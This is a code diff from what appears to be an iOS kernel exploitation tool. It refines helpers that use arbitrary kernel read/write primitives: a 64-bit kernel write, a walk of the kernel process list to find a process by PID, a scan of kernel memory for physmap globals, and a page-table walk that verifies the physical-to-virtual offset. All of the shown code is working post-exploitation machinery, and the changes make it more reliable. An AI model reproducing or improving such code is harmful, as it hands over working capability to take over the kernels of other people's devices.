@@ -177,7 +177,7 @@ int shim_kreadbuf(uint64_t kva, void *buf, size_t size) {
 void shim_kwrite64(uint64_t kva, uint64_t val) {
     if (!gPrimitives.kwritebuf) return;
     uint8_t tmp[32];
-    gPrimitives.kreadbuf(kva, tmp, 32);
+    if (shim_kreadbuf(kva, tmp, 32) != 0) return;
     *(uint64_t *)tmp = val;
     gPrimitives.kwritebuf(kva, tmp, 32);
 }
@@ -201,9 +201,9 @@ uint64_t shim_proc_find(pid_t pid) {
     for (int i = 0; i < 2048 && proc; i++) {
         int32_t p_pid = (int32_t)(shim_kread64(proc + KOFF_PROC_PID) & 0xFFFFFFFF);
         if (p_pid == pid) return proc;
-        uint64_t next = shim_kread64(proc + 0x8);
-        if (!next || next < 0xfffffff000000000ULL) break;
-        proc = next | 0xffffff8000000000ULL;
+        uint64_t next = shim_kread_ptr(proc + 0x8);
+        if (!next) break;
+        proc = next;
     }
     return 0;
 }
@@ -217,8 +217,9 @@ static int scan_for_physmap_globals(uint64_t lo, uint64_t hi,
                                     uint64_t dram_base, uint64_t ttep_pa,
                                     uint64_t *out_virt, uint64_t *out_phys)
 {
-    int total = (int)((hi - lo) / 8);
-    int progress = 0, candidates = 0;
+    uint64_t total = (hi - lo) / 8;
+    uint64_t progress = 0;
+    int candidates = 0;
 
     #define SCAN_BLK 4
     uint64_t blk[SCAN_BLK];
@@ -235,8 +236,9 @@ static int scan_for_physmap_globals(uint64_t lo, uint64_t hi,
         for (int bi = 0; bi < nvals; bi++) {
             progress++;
             if ((progress % 8192) == 0)
-                snow_log("[shim]   scan %d/%d (%d%%)",
-                         progress, total, (int)((uint64_t)progress * 100 / total));
+                snow_log("[shim]   scan %llu/%llu (%d%%)",
+                         (unsigned long long)progress, (unsigned long long)total,
+                         total ? (int)(progress * 100 / total) : 0);
 
             uint64_t v = blk[bi];
             if (v < 0xffffff8000000000ULL) continue;
@@ -323,9 +325,14 @@ static int discover_physmap(void) {
     /* ==== Phase 2: Extended pmap struct dump (64 slots = 512 bytes) ==== */
     #define PMAP_SCAN_SLOTS 64
     uint64_t vals[PMAP_SCAN_SLOTS];
+    memset(vals, 0, sizeof(vals));
     snow_log("[shim] pmap struct dump (%d slots):", PMAP_SCAN_SLOTS);
+    if (shim_kreadbuf(kpmap_ptr, vals, PMAP_SCAN_SLOTS * 8) != 0) {
+        snow_log("[shim] WARN: bulk pmap read failed, falling back to individual");
+        for (int i = 0; i < PMAP_SCAN_SLOTS; i++)
+            vals[i] = shim_kread64(kpmap_ptr + (uint64_t)i * 8);
+    }
     for (int i = 0; i < PMAP_SCAN_SLOTS; i++) {
-        vals[i] = shim_kread64(kpmap_ptr + (uint64_t)i * 8);
         if (vals[i] != 0)
             snow_log("[shim]   +0x%03x = %016llx", i * 8, (unsigned long long)vals[i]);
     }
@@ -623,10 +630,36 @@ physmap_found:
     snow_log("[shim] gVirtBase=%llx gPhysBase=%llx",
              (unsigned long long)best_virt, (unsigned long long)best_phys);
     snow_log("[shim] physmap_offset = %llx", (unsigned long long)g_physmap_offset);
-    snow_log("[shim] reads used: %u / %u", g_kread_count, g_kread_limit);
-    snow_log("[shim] phystokv(ttep) = %llx (not verified — SPTM may unmap PT pages)",
-             (unsigned long long)(ttep_pa + g_physmap_offset));
 
+    /* ==== Verification: lightweight page table walk ====
+     * Read L0→L1 entries for ttep's KVA to confirm the offset produces
+     * a valid translation. Only 2-3 extra reads. */
+    {
+        uint64_t verify_kva = ttep_pa + g_physmap_offset;
+        int v_ok = 0;
+        if (verify_kva >= 0xffffffc000000000ULL && ttep_pa) {
+            uint64_t l0_idx = (verify_kva >> 39) & 0x1FF;
+            uint64_t l0e = shim_kread64(ttep_pa + g_physmap_offset + l0_idx * 8);
+            if (l0e && (l0e & 3) == 3) {
+                uint64_t l1_base = l0e & 0x0000FFFFFFFFF000ULL;
+                uint64_t l1_idx = (verify_kva >> 30) & 0x1FF;
+                uint64_t l1_kva = l1_base + g_physmap_offset + l1_idx * 8;
+                if (l1_kva >= 0xffffffc000000000ULL) {
+                    uint64_t l1e = shim_kread64(l1_kva);
+                    if (l1e && (l1e & 3)) {
+                        v_ok = 1;
+                        snow_log("[shim] VERIFY OK: L0[%llu]=%llx L1[%llu]=%llx",
+                                 (unsigned long long)l0_idx, (unsigned long long)l0e,
+                                 (unsigned long long)l1_idx, (unsigned long long)l1e);
+                    }
+                }
+            }
+            if (!v_ok)
+                snow_log("[shim] VERIFY WARN: page table walk for phystokv(ttep) failed");
+        }
+    }
+
+    snow_log("[shim] reads used: %u / %u", g_kread_count, g_kread_limit);
     return 0;
 
     #undef IS_KVA
